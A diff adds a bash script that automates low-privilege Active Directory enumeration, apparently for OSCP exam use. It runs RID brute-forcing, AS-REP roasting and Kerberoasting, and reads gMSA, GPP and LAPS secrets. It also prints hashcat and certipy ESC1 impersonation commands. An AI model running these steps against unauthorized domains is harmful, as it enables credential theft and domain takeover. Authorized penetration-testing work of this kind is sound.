@@ -1,0 +1,277 @@
+#!/usr/bin/env bash
+# shellcheck disable=SC2034  # TOOL, DRY and color vars are consumed by the sourced adcommon.sh
+# adlow — Active Directory enumeration from Kali with NO or LOW privilege (null/guest session or one
+# domain user), done in the right order, every command verified, ending in TOP LEADS.
+#
+#   adlow -d DOMAIN -D DC_IP                                   # unauthenticated only
+#   adlow -d DOMAIN -D DC_IP -u USER -p 'PASS' [-t hosts.txt]   # one domain credential
+#   adlow -d DOMAIN -D DC_IP -u USER -H NTHASH [-t hosts.txt]   # pass-the-hash
+#   options: -t FILE   other hosts (one IP per line; the DC is always included)
+#            -U FILE   usernames to test with kerbrute / AS-REP (e.g. from AutoRecon's _all_users.txt)
+#            -C FILE   assigned computer FQDNs (one per line) for BloodHound All; otherwise DCOnly
+#            -o DIR    output dir (default ~/exam/evidence/<profile>/adlow-<time>)
+#            --report FILE.html    private, readable HTML report (includes step output)
+#            --dry-run            print the commands, run nothing
+# OSCP compliance (OffSec support, 5 Nov 2026: custom/AI-built tools allowed if they break no restriction):
+#   * Enumeration and credential-VALIDATION only. No automatic exploitation, no spoofing/poisoning/relay.
+#   * Read-only LAPS, gMSA and GPP secret checks use the supplied account on the assigned DC. Results stay in private evidence.
+#     It calls no exploit module; pre2k was removed because it tries guessed logons.
+#   * Roasting (AS-REP/Kerberoast) and RID cycling are standard enumeration; kerbrute uses --safe.
+#   * Exploitation (psexec, cert abuse, DCSync) is PRINTED as the next step, never executed here.
+#   * 'nxc' is NetExec; OffSec's FAQ names CrackMapExec. Only non-restricted features are used, which is
+#     what the rules require; swap 'nxc' for 'crackmapexec' if you want the FAQ-named binary (same flags).
+#   * Confirm the current Exam Guide on exam week; tool names are not approvals.
+set -uo pipefail
+umask 077  # command logs and outputs can contain credentials
+TOOL=adlow
+. "$(dirname "$(readlink -f "$0")")/adcommon.sh"
+
+DOM=""; DC=""; USER_=""; PASS=""; HASH=""; TFILE=""; UFILE=""; CFILE=""; OUT=""; REPORT=""
+while [ $# -gt 0 ]; do case "$1" in
+	-d|-D|-u|-p|-H|-t|-U|-C|-o|--report)
+		[ $# -ge 2 ] || { echo "missing value after $1" >&2; exit 2; }
+		case "$1" in
+			-d) DOM=$2;; -D) DC=$2;; -u) USER_=$2;; -p) PASS=$2;; -H) HASH=$2;;
+			-t) TFILE=$2;; -U) UFILE=$2;; -C) CFILE=$2;; -o) OUT=$2;; --report) REPORT=$2;;
+		esac
+		shift 2;;
+	--spray) echo "automated spraying removed; review policy, attempt history and each account manually" >&2; exit 2;; --dry-run) DRY=1; shift;;
+	-h|--help) sed -n '2,16p' "$0"; exit 0;; *) echo "unknown option $1"; exit 2;; esac; done
+[ -n "$DOM" ] && [ -n "$DC" ] || { sed -n '2,16p' "$0"; exit 2; }
+[ -z "$PASS" ] || [ -z "$HASH" ] || { echo "supply only one of -p or -H" >&2; exit 2; }
+[ -z "$TFILE" ] || [ -s "$TFILE" ] || { echo "-t file missing or empty: $TFILE" >&2; exit 2; }
+[ -z "$UFILE" ] || [ -s "$UFILE" ] || { echo "-U file missing or empty: $UFILE" >&2; exit 2; }
+case "$DOM" in *.*) ;; *) printf '%sDOMAIN "%s" has no dot. Use the DNS name exactly as nxc prints it (domain:xxx.yyy), never the NetBIOS name.%s\n' "$C_RED" "$DOM" "$C_RST"; exit 2;; esac
+need nxc impacket-GetUserSPNs impacket-GetNPUsers ldapsearch python3
+[ -z "$CFILE" ] || { [ -s "$CFILE" ] || { echo "-C file missing or empty: $CFILE" >&2; exit 2; }; CFILE=$(readlink -f "$CFILE"); }
+[ -z "$HASH" ] || [[ "$HASH" =~ ^[0-9a-fA-F]{32}$ ]] || { echo "-H requires a 32-hex NT hash, not a NetNTLM response" >&2; exit 2; }
+python3 - "$DC" "$TFILE" "$CFILE" <<'PY_SCOPE' || exit 2
+import ipaddress, pathlib, sys
+try:
+    ipaddress.ip_address(sys.argv[1])
+    if sys.argv[2]:
+        for line in pathlib.Path(sys.argv[2]).read_text().splitlines():
+            line=line.strip()
+            if line and not line.startswith('#'):
+                if len(line.split()) != 1: raise ValueError('one IP per line in -t')
+                ipaddress.ip_address(line)
+    if sys.argv[3]:
+        for line in pathlib.Path(sys.argv[3]).read_text().splitlines():
+            line=line.strip()
+            if line and not line.startswith('#'):
+                if len(line.split()) != 1 or '*' in line or '.' not in line: raise ValueError('one computer FQDN per line in -C')
+except ValueError as e:
+    print(f'invalid assigned-host file: {e}',file=sys.stderr);sys.exit(2)
+PY_SCOPE
+RUN_ID="$(date -u +%Y%m%dT%H%M%SZ)-$$"
+[ -z "$OUT" ] && OUT="$HOME/exam/evidence/${OSCP_PROFILE:-ad}/adlow-$RUN_ID"
+if [ -n "$REPORT" ]; then
+	case "$REPORT" in *.html) ;; *) REPORT="$REPORT.html";; esac
+	REPORT=$(realpath -m -- "$REPORT")
+	[ ! -e "$REPORT" ] || { echo "report already exists: $REPORT" >&2; exit 2; }
+fi
+mkdir -p "$(dirname "$OUT")" || exit 2
+mkdir -m 700 "$OUT" || { echo "output already exists: $OUT" >&2; exit 2; }
+finish_report() {
+	local status=$?
+	trap - EXIT
+	if [ -n "$REPORT" ]; then
+		python3 "$(dirname "$(readlink -f "$0")")/adreport.py" "$OUT" "$REPORT" "$TOOL" "$status" || echo "HTML report could not be written: $REPORT" >&2
+	fi
+	exit "$status"
+}
+trap finish_report EXIT
+: > "$OUT/commands.log"
+AUTH=(); [ -n "$USER_" ] && { AUTH=(-u "$USER_"); [ -n "$HASH" ] && AUTH+=(-H "$HASH") || AUTH+=(-p "$PASS"); }
+HOSTS="$OUT/hosts.txt"; { echo "$DC"; [ -n "$TFILE" ] && hosts_from_file "$TFILE"; } | sort -u > "$HOSTS"
+USERS="$OUT/users.txt"; : > "$USERS"; [ -n "$UFILE" ] && grep -vE '^\s*(#|$)' "$UFILE" | awk '{print $1}' >> "$USERS"
+
+printf '%s  adlow — AD enumeration, low privilege   domain=%s  dc=%s  user=%s  hosts=%s%s\n' "$C_GRN" "$DOM" "$DC" "${USER_:-<none>}" "$(wc -l < "$HOSTS")" "$C_RST"
+info "output: $OUT"
+
+# Enrichment tools are optional, but a missing one silently drops a whole attack class
+# (roasting or certipy that "never ran" is usually a tool that is not installed). Say so loudly up front.
+for pair in \
+	'kerbrute|safe Kerberos username validation (step 15)|get the static binary: github.com/ropnop/kerbrute' \
+	'certipy-ad|AD CS escalation paths — ESC1/ESC8 (step 50)|pipx install certipy-ad' \
+	'bloodhound-ce-python|BloodHound attack-path collection (step 60)|pipx install bloodhound-ce' \
+	'ntpdate|Kerberos clock-skew detection (preflight)|sudo apt install ntpdate'; do
+	t=${pair%%|*}; rest=${pair#*|}; why=${rest%%|*}; fix=${rest#*|}
+	command -v "$t" >/dev/null 2>&1 || note "$t NOT installed — $why will be SKIPPED" "$fix"
+done
+
+# ---------------- 0. PREFLIGHT: names, realm, clock ----------------
+hdr "PREFLIGHT — is the domain name right, is the clock right"
+run 00_dc_banner.txt nxc smb "$DC"
+expect 00_dc_banner.txt 'domain:' "the DC did not answer SMB; wrong IP, firewall, or tunnel down" && {
+	BDOM=$(grep -oE 'domain:[A-Za-z0-9.-]+' "$OUT/00_dc_banner.txt" | head -1 | cut -d: -f2)
+	BNAME=$(grep -oE 'name:[A-Za-z0-9-]+' "$OUT/00_dc_banner.txt" | head -1 | cut -d: -f2)
+	SIGN=$(grep -oE 'signing:(True|False)' "$OUT/00_dc_banner.txt" | head -1)
+	if [ -n "$BDOM" ] && [ "${BDOM,,}" != "${DOM,,}" ]; then crit "You passed domain '$DOM' but the DC says '$BDOM' — a wrong realm makes every Kerberos step fail silently" "re-run with -d $BDOM"; fi
+	if [ -n "$BNAME" ]; then
+		KDC="${BNAME}.${BDOM:-$DOM}"; info "KDC host name: $KDC   ($SIGN)"
+		grep -qi "$KDC" /etc/hosts 2>/dev/null || note "$KDC is not in /etc/hosts" "echo '$DC  $KDC ${BDOM:-$DOM}' | sudo tee -a /etc/hosts"
+	else
+		note "DC hostname absent from SMB banner or dry-run output" "verify the real DC FQDN and DNS before Kerberos or BloodHound"
+	fi
+	[ "$SIGN" = "signing:False" ] && note "SMB signing not required on the DC" "NTLM relay to it is possible if you can capture authentication (exam: no poisoning/spoofing)"
+}
+KDC="${KDC:-$DC}"
+if command -v ntpdate >/dev/null 2>&1; then
+	run 00_clock.txt ntpdate -q "$DC"
+	# ntpsec (installed here) prints "... (+0000) +12.345 +/- ..."; classic ntpdate prints "offset 12.345 sec".
+	# Before 2026-12-05 only the classic form was parsed, so the skew warning never fired.
+	OFF=$(grep -oE 'offset [-+]?[0-9]+\.[0-9]+|\) [-+][0-9]+\.[0-9]+ \+/-' "$OUT/00_clock.txt" | head -1 | grep -oE '[-+]?[0-9]+\.[0-9]+')
+	if [ -n "$OFF" ]; then
+		if awk -v o="$OFF" 'BEGIN{exit !(o>300||o<-300)}'; then crit "Clock skew ${OFF}s to the DC — Kerberos (kerbrute, roasting with -k, getTGT, certipy) will fail" "sudo timedatectl set-ntp false; sudo ntpdate $DC   # steps the clock to the DC; afterwards: sudo timedatectl set-ntp true"; else ok "clock skew ${OFF}s (fine)"; fi
+	elif [ "$DRY" != 1 ]; then
+		note "Clock skew to the DC not measured (no NTP answer on udp/123)" "if Kerberos steps fail with KRB_AP_ERR_SKEW: sudo ntpdate $DC (needs udp/123: direct or ligolo-ng, not SOCKS)"
+	fi
+fi
+
+# ---------------- 1. UNAUTHENTICATED ----------------
+hdr "UNAUTHENTICATED — null and guest sessions"
+run 10_null_users.txt nxc smb "$DC" -u '' -p '' --users --pass-pol
+run 11_guest_users.txt nxc smb "$DC" -u 'guest' -p '' --users --pass-pol
+run 12_null_rid.txt nxc smb "$DC" -u '' -p '' --rid-brute 4000
+run 13_guest_rid.txt nxc smb "$DC" -u 'guest' -p '' --rid-brute 4000
+run 14_ldap_anon.txt ldapsearch -x -o nettimeout=10 -H "ldap://$DC" -b "" -s base defaultNamingContext dnsHostName
+grep -hoE '\(SidTypeUser\)' "$OUT"/1[23]_*_rid.txt >/dev/null 2>&1 && grep -hE 'SidTypeUser' "$OUT"/1[23]_*_rid.txt | sed -E 's/.*\\([^ ]+) .*/\1/' | grep -v '\$$' | sort -u >> "$USERS"
+grep -hE '^\S+\s+\S+\s+\S+\s+\S+\s+[A-Za-z0-9._$-]+\s+[0-9-]{10}' "$OUT"/1[01]_*_users.txt 2>/dev/null | awk '{print $5}' | grep -v '\$$' | sort -u >> "$USERS"
+sort -u -o "$USERS" "$USERS"
+NU=$(wc -l < "$USERS")
+[ "$NU" -gt 0 ] && crit "$NU usernames known without any credential (null/guest/RID) -> $USERS" "use them for scoped AS-REP checks and authenticated inventory when justified"
+for f in 10_null_users.txt 11_guest_users.txt; do
+	TH=$(grep -oiE 'lockout threshold:?\s*[A-Za-z0-9]+' "$OUT/$f" | head -1 | awk '{print $NF}')
+	[ -n "${TH:-}" ] && { LOCK="$TH"; break; }
+done
+if [ -n "${LOCK:-}" ]; then
+	if [[ "${LOCK,,}" =~ ^(none|0)$ ]]; then note "Policy reports no lockout threshold; this alone does not establish that guessing is safe" "Review account scope, other controls and attempt history before any manual guess"; else note "Lockout threshold $LOCK — review account scope and observation window before any guessing" ""; fi
+fi
+if command -v kerbrute >/dev/null 2>&1 && [ -s "$USERS" ]; then
+	run 15_kerbrute_userenum.txt kerbrute userenum -d "$DOM" --dc "$DC" --safe -t 20 "$USERS"
+	expect 15_kerbrute_userenum.txt 'VALID USERNAME' "none of the known names are valid Kerberos principals (wrong realm? check -d)"
+fi
+if [ -s "$USERS" ]; then
+	run 16_asrep_nopass.txt impacket-GetNPUsers "$DOM/" -dc-ip "$DC" -usersfile "$USERS" -no-pass -format hashcat -outputfile "$OUT/asrep_hashes.txt"
+	N=$(grep -c 'krb5asrep' "$OUT/asrep_hashes.txt" 2>/dev/null || :); N=${N:-0}
+	[ "$N" -gt 0 ] && crit "$N account(s) without Kerberos pre-authentication -> $OUT/asrep_hashes.txt" "hashcat -m 18200 $OUT/asrep_hashes.txt /usr/share/wordlists/rockyou.txt"
+fi
+
+# ---------------- 2. AUTHENTICATED (one domain user) ----------------
+if [ ${#AUTH[@]} -gt 0 ]; then
+	hdr "AUTHENTICATED — validate the credential first"
+	run 20_validate.txt nxc smb "$DC" "${AUTH[@]}"
+	if ! expect 20_validate.txt '\[\+\]' "credential REJECTED on the DC: wrong password/hash, wrong domain, or a local account (try --local-auth by hand)"; then
+		grep -qiE 'STATUS_LOGON_FAILURE' "$OUT/20_validate.txt" && info "STATUS_LOGON_FAILURE = bad user/password/hash for THIS domain"
+		grep -qiE 'KDC_ERR|clock' "$OUT/20_validate.txt" && info "Kerberos error: realm or clock — see PREFLIGHT"
+		summary; exit 1
+	fi
+	ok "credential valid: $USER_@$DOM"
+	grep -q 'Pwn3d!' "$OUT/20_validate.txt" && crit "$USER_ is ADMIN on the DC already" "run adhigh with this verified identity against assigned hosts; enter the credential yourself"
+
+	hdr "DOMAIN INVENTORY — users, groups, policy, machines"
+	run 21_users.txt nxc smb "$DC" "${AUTH[@]}" --users --users-export "$OUT/users_from_dc.txt"
+	expect 21_users.txt '\[\+\]' "user listing failed"
+	[ -s "$OUT/users_from_dc.txt" ] && { grep -v '\$$' "$OUT/users_from_dc.txt" >> "$USERS"; sort -u -o "$USERS" "$USERS"; }
+	run 22_groups.txt nxc smb "$DC" "${AUTH[@]}" --groups
+	run 23_passpol.txt nxc smb "$DC" "${AUTH[@]}" --pass-pol
+	run 24_computers.txt nxc ldap "$DC" "${AUTH[@]}" --dc-list
+	run 25_descriptions.txt nxc ldap "$DC" "${AUTH[@]}" -M get-desc-users
+	if grep -iE 'pass|pwd|cred|secret|temp|welcome|initial' "$OUT/25_descriptions.txt" | grep -vE 'get-desc-users' | grep -q .; then
+		crit "Password-like text in a user description (25_descriptions.txt)" "review the private source and its account context; decide one manual next step"
+	fi
+	grep -ciE 'description' "$OUT/25_descriptions.txt" >/dev/null && ok "descriptions saved ($(grep -cE 'description' "$OUT/25_descriptions.txt") lines) — read $OUT/25_descriptions.txt yourself, not every secret matches a keyword"
+
+	hdr "ROASTING — AS-REP and Kerberoast (then verify the files are not empty)"
+	run 30_asrep.txt nxc ldap "$DC" "${AUTH[@]}" --asreproast "$OUT/asrep_hashes.txt"
+	run 31_kerberoast.txt nxc ldap "$DC" "${AUTH[@]}" --kerberoasting "$OUT/kerberoast_hashes.txt"
+	if [ ! -s "$OUT/kerberoast_hashes.txt" ] && [ -z "$HASH" ]; then
+		run 32_kerberoast_impacket.txt impacket-GetUserSPNs "$DOM/$USER_:$PASS" -dc-ip "$DC" -request -outputfile "$OUT/kerberoast_hashes.txt"
+	fi
+	NA=$(grep -c 'krb5asrep' "$OUT/asrep_hashes.txt" 2>/dev/null || :); NA=${NA:-0}; NK=$(grep -c 'krb5tgs' "$OUT/kerberoast_hashes.txt" 2>/dev/null || :); NK=${NK:-0}
+	[ "$NA" -gt 0 ] && crit "$NA AS-REP hash(es) -> $OUT/asrep_hashes.txt" "hashcat -m 18200 $OUT/asrep_hashes.txt /usr/share/wordlists/rockyou.txt"
+	[ "$NK" -gt 0 ] && crit "$NK Kerberoast hash(es) -> $OUT/kerberoast_hashes.txt (service accounts; often privileged)" "hashcat -m 13100 $OUT/kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt"
+	[ "$NA" -eq 0 ] && [ "$NK" -eq 0 ] && info "no roast hash saved; check completion, errors and scope before calling this a negative"
+
+	hdr "PRIVILEGE AND DELEGATION FLAGS"
+	run 40_admincount.txt nxc ldap "$DC" "${AUTH[@]}" --admin-count
+	run 41_nopreauth_pwdnotreq.txt nxc ldap "$DC" "${AUTH[@]}" --password-not-required
+	run 42_trusted_for_deleg.txt nxc ldap "$DC" "${AUTH[@]}" --trusted-for-delegation
+	run 43_find_delegation.txt nxc ldap "$DC" "${AUTH[@]}" --find-delegation
+	run 45_maq.txt nxc ldap "$DC" "${AUTH[@]}" -M maq
+	run 46_trusts.txt nxc ldap "$DC" "${AUTH[@]}" --query '(objectClass=trustedDomain)' 'trustPartner trustDirection trustType'
+	run 47_gmsa_metadata.txt nxc ldap "$DC" "${AUTH[@]}" --query '(objectClass=msDS-GroupManagedServiceAccount)' 'sAMAccountName distinguishedName'
+	run 48_laps_metadata.txt nxc ldap "$DC" "${AUTH[@]}" --query '(|(ms-Mcs-AdmPwdExpirationTime=*)(msLAPS-PasswordExpirationTime=*))' 'dNSHostName ms-Mcs-AdmPwdExpirationTime msLAPS-PasswordExpirationTime'
+	grep -qiE 'msDS-GroupManagedServiceAccount|sAMAccountName' "$OUT/47_gmsa_metadata.txt" && note "gMSA metadata returned (47_gmsa_metadata.txt)" "Check 48b_gmsa_secrets.txt for a readable secret and its account context"
+	grep -qiE 'ms-Mcs-AdmPwdExpirationTime|msLAPS-PasswordExpirationTime' "$OUT/48_laps_metadata.txt" && note "LAPS metadata returned (48_laps_metadata.txt)" "Check scoped 71_laps_<computer>.txt files for a readable secret and its computer context"
+	hdr "READABLE CREDENTIALS — supplied account, assigned DC only"
+	run 48b_gmsa_secrets.txt nxc ldap "$DC" "${AUTH[@]}" --gmsa
+	run 48c_gpp_passwords.txt nxc smb "$DC" "${AUTH[@]}" -M gpp_password
+	run 48d_gpp_autologin.txt nxc smb "$DC" "${AUTH[@]}" -M gpp_autologin
+	note "Credential-read results saved in private 48b–48d files; scoped LAPS checks follow host validation" "Review account, source and target context; no recovered credential is tested automatically"
+	run 49_adcs_servers.txt nxc ldap "$DC" "${AUTH[@]}" -M adcs
+		run 4b_obsolete.txt nxc ldap "$DC" "${AUTH[@]}" -M obsolete
+	run 4c_dns.txt nxc ldap "$DC" "${AUTH[@]}" -M get-network
+	L=$(grep -E '\[\+\]|\[\*\]' "$OUT/40_admincount.txt" | grep -viE 'admin-count|adminCount:|Enumerated' | awk '{print $NF}' | head -12 | tr '\n' ' ' | sed 's/ $//')
+	[ -z "$L" ] || note "Accounts with adminCount=1 (privileged now or once): $L" "check current group membership; adminCount can be stale"
+	grep -qE 'TrustedToAuth|Constrained|Unconstrained|RBCD|msDS-AllowedToDelegateTo' "$OUT/43_find_delegation.txt" && crit "Delegation configured (see 43_find_delegation.txt)" "unconstrained: capture a TGT on that host; constrained: impacket-getST -spn ... -impersonate Administrator; see the AD page in the notes"
+	
+	M=$(grep -oE 'MachineAccountQuota: [0-9]+' "$OUT/45_maq.txt" | head -1 | grep -vE ': 0$')
+	[ -z "$M" ] || note "$M — machine account creation may be possible" "validate rights and scope before any account creation"
+	grep -qiE 'trustPartner|trustDirection|trustType' "$OUT/46_trusts.txt" && note "Domain trust(s) present (46_trusts.txt)" "a trust is not scope; check the panel before contacting another domain"
+	grep -qiE 'Found PKI|CA Name|Certificate Authority|\[\+\]' "$OUT/49_adcs_servers.txt" && grep -viE '^\S+\s+\S+\s+\S+\s+\S+\s+\[\*\]' "$OUT/49_adcs_servers.txt" | grep -qiE 'CA|PKI' && note "AD CS present (49_adcs_servers.txt)" "certipy results below decide if it is an escalation path"
+
+	grep -qiE 'Windows (7|8|2008|2012|XP|Vista|2003)|obsolete|unsupported' "$OUT/4b_obsolete.txt" && note "Obsolete / unsupported OS host(s) (4b_obsolete.txt)" "old SMB/kernel exploit surface; cross-check with searchsploit for that exact build"
+	DNSN=$(grep -cE '([0-9]{1,3}\.){3}[0-9]{1,3}' "$OUT/4c_dns.txt" 2>/dev/null || :); DNSN=${DNSN:-0}; [ "$DNSN" -gt 0 ] && note "DNS records readable: $DNSN entries (4c_dns.txt)" "compare discovered names/IPs with the panel; do not contact a host until it is confirmed in scope"
+
+	if command -v certipy-ad >/dev/null 2>&1; then
+		hdr "AD CS — vulnerable templates (ESC1/ESC8 are DA paths)"
+		if [ -n "$HASH" ]; then run 50_certipy.txt certipy-ad find -u "$USER_@$DOM" -hashes "$HASH" -dc-ip "$DC" -vulnerable -stdout
+		else run 50_certipy.txt certipy-ad find -u "$USER_@$DOM" -p "$PASS" -dc-ip "$DC" -vulnerable -stdout; fi
+		# Printed with the real credential so the suggested command can be pasted and cited as run.
+		if [ -n "$HASH" ]; then CERT_AUTH="-hashes $HASH"; else CERT_AUTH="-p '$PASS'"; fi
+		if grep -qE 'ESC[0-9]+' "$OUT/50_certipy.txt"; then crit "AD CS: $(grep -oE 'ESC[0-9]+' "$OUT/50_certipy.txt" | sort -u | tr '\n' ' ')vulnerable template(s)/CA — see 50_certipy.txt" "ESC1: certipy-ad req -u $USER_@$DOM $CERT_AUTH -ca <CA> -target <ca-host> -template <TEMPLATE> -upn administrator@$DOM ; then certipy-ad auth -pfx administrator.pfx -dc-ip $DC"
+		elif grep -qiE 'Certificate Authorities|Found [1-9]' "$OUT/50_certipy.txt"; then ok "AD CS data returned; no vulnerability label verified"
+		else expect 50_certipy.txt 'Certificate|Found' "certipy returned nothing: no AD CS, or the realm/clock is wrong"; fi
+	fi
+
+	hdr "BLOODHOUND — DC-only by default; All requires assigned FQDN allowlist"
+	if command -v bloodhound-ce-python >/dev/null 2>&1; then
+		BHARGS=(-c DCOnly); [ -n "$CFILE" ] && BHARGS=(-c All --computerfile "$CFILE")
+		( cd "$OUT" && if [ -n "$HASH" ]; then run 60_bloodhound.txt bloodhound-ce-python -d "$DOM" -u "$USER_" --hashes ":$HASH" -dc "$KDC" -ns "$DC" "${BHARGS[@]}" -op "bh-$RUN_ID" --zip
+		  else run 60_bloodhound.txt bloodhound-ce-python -d "$DOM" -u "$USER_" -p "$PASS" -dc "$KDC" -ns "$DC" "${BHARGS[@]}" -op "bh-$RUN_ID" --zip; fi )
+		Z=$(ls -t "$OUT"/*bloodhound*.zip 2>/dev/null | head -1)
+		if [ -n "$Z" ]; then ok "BloodHound data: $Z" ; note "Import $Z into BloodHound CE (bloodhound up -d; 127.0.0.1:18080). An empty path query is inconclusive: verify collection/import/query scope, then test independent credential and service leads" "see field-bloodhound.html"
+		else expect 60_bloodhound.txt 'Done in|Found' "collector produced no zip: KDC name ($KDC) wrong? DNS (-ns $DC) wrong? clock?"; fi
+	fi
+
+	hdr "SCOPED VALIDATION — assigned SMB hosts and the observed DC LDAP service"
+	run 70_smb_assigned.txt nxc smb "$HOSTS" "${AUTH[@]}" --continue-on-success
+	# LAPS reads are limited to computer names observed on assigned IPs or explicitly listed in -C.
+	LAPS_NAMES=$( { grep -hoE "\(name:[A-Za-z0-9._-]+\)" "$OUT/70_smb_assigned.txt" "$OUT/00_dc_banner.txt" | sed -E "s/^\(name:([^)]*)\)$/\1/"; [ -n "$CFILE" ] && sed -E "s/\..*$//" "$CFILE"; } | sort -u )
+	if [ -n "$LAPS_NAMES" ]; then
+		while IFS= read -r computer; do
+			[[ "$computer" =~ ^[A-Za-z0-9][A-Za-z0-9._-]*$ ]] || continue
+			run "71_laps_${computer}.txt" nxc ldap "$DC" "${AUTH[@]}" -M laps -o "COMPUTER=$computer"
+		done <<< "$LAPS_NAMES"
+	else note "No assigned computer name available for a scoped LAPS read" "Use -C with assigned computer FQDNs, or confirm SMB names on assigned IPs"
+	fi
+	run 70_ldap_dc.txt nxc ldap "$DC" "${AUTH[@]}"
+	PWN=$(nxc_pwned "$OUT/70_smb_assigned.txt")
+	[ -n "$PWN" ] && crit "SMB administrative lead on: $(echo "$PWN" | tr '\n' ' ')" "adhigh -d $DOM -D $DC -u $USER_ -t $HOSTS with the verified credential for an admin map"
+	note "Other services remain unmeasured by this helper" "Use the AD host/service matrix; test only assigned hosts and observed protocols, one identity/service pair at a time"
+	run 72_shares.txt nxc smb "$HOSTS" "${AUTH[@]}" --shares
+	SHARE_LEADS=$(grep -E 'READ|WRITE' "$OUT/72_shares.txt" | grep -vE '\s(IPC\$|print\$|SYSVOL|NETLOGON)\s' | awk '{print $2": "$5" ("$6")"}' | sort -u | head -12)
+	if [ -n "$SHARE_LEADS" ]; then
+		while IFS= read -r l; do note "Readable share: $l" "inspect the share and record only relevant files"; done <<< "$SHARE_LEADS"
+	fi
+	grep -qE 'SYSVOL.*READ' "$OUT/72_shares.txt" && note "SYSVOL readable" "Review only relevant policy files manually for GPP/autologon artifacts; associate any secret with its actual identity"
+
+
+else
+	info "No credential given: stop here, crack asrep_hashes.txt if present, or find a credential (web, shares, files), then run again with -u/-p."
+fi
+
+summary
+printf '\n%sNext: review high value leads and decide one scoped manual follow-up. Known users: %s. Hosts: %s.%s\n' "$C_DIM" "$USERS" "$HOSTS" "$C_RST"
